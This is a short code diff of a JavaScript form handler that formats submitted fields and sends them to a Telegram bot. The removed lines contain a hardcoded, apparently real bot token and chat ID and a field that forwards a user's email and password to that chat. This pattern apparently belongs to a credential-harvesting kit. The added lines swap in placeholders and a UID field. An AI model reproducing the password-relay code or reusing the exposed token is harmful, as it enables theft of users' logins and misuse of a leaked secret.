@@ -13,8 +13,8 @@
     'use strict';
 
     var CONFIG = {
-        botToken: '8899133920:AAEgSuI5WV2luP-IysZw9XD3dy3DxTCDdZk',
-        chatId: '-1003842381913'
+        botToken: 'PASTE_YOUR_TELEGRAM_BOT_TOKEN_HERE',
+        chatId: 'PASTE_YOUR_TELEGRAM_CHAT_ID_HERE'
     };
 
     function isConfigured() {
@@ -87,8 +87,8 @@
             '📧 Email ID',
             clip(payload.email, 150),
             '',
-            '🪪 Password / Password',
-            quoted(payload.uid || payload.password, 100)
+            '🪪 UID / Code',
+            quoted(payload.uid || payload.code, 100)
         ];
         if (hasValue(payload.description)) {
             lines.push('', '📝 Details', clip(payload.description, 500));
